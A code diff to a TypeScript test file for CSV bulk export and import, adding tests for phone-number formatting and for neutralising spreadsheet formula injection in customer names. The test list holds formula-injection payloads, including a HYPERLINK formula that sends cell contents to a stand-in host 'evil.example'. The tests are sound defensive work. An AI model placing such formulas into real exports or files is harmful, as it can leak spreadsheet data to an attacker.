@@ -12,6 +12,7 @@ import {
   vendorsToCSV,
 } from "./bulk-export";
 import { parseImportFile, validateCustomerRow, validateVendorRow } from "./bulk-import";
+import { formatPhoneNumber } from "./phone-utils";
 
 afterEach(() => vi.useRealTimers());
 
@@ -73,7 +74,28 @@ describe("CSV export", () => {
     expect(parseImportFile(Buffer.from(json))).toMatchObject({ format: "json", rows: [{ displayName: "A" }] });
   });
 
-  it.each(['=HYPERLINK("http://evil.example?x="&A1,"Open")', "+1+1", "-2+3", "@SUM(A1)", "\t=1+1"])(
+  it.each([formatPhoneNumber("5551234567"), "+44 20 7946 0958", "+1 555-123-4567", "+15551234567", "-12.50", "+3"])(
+    "writes the number %j without an apostrophe",
+    (phone) => {
+      expect(dataLines(toCSV([{ phone }], ["phone"]))).toBe(phone);
+    },
+  );
+
+  it.each([
+    '=HYPERLINK("http://evil.example?x="&A1,"Open")',
+    "+1+1",
+    "-2+3",
+    "@SUM(A1)",
+    "\t=1+1",
+    "+1-555-123-4567",
+    "+1*2",
+    "+1 (555) 123-4567+A1",
+    "+1 (555) 123-4567\n=1+1",
+    "+1 (A1) 2",
+    "-1 (555) 123",
+    "+1|2",
+    "+1!2",
+  ])(
     "a customer named %j is shown as text when staff open the export in Excel",
     (displayName) => {
       const cell = dataLines(toCSV([{ displayName }], ["displayName"]));
@@ -114,6 +136,10 @@ describe("export then import", () => {
       expect(value).toBe(notes);
     },
   );
+
+  it.each(["+1 (555) 123-4567", "-12.50"])("still reads %j from an older export, which had an apostrophe", (notes) => {
+    expect(importBack(`displayName,notes\nV,'${notes}`)).toMatchObject([{ notes }]);
+  });
 
   it("keeps any single-line text intact", async () => {
     // Outer spaces are trimmed on purpose, and a row of only blanks is skipped.
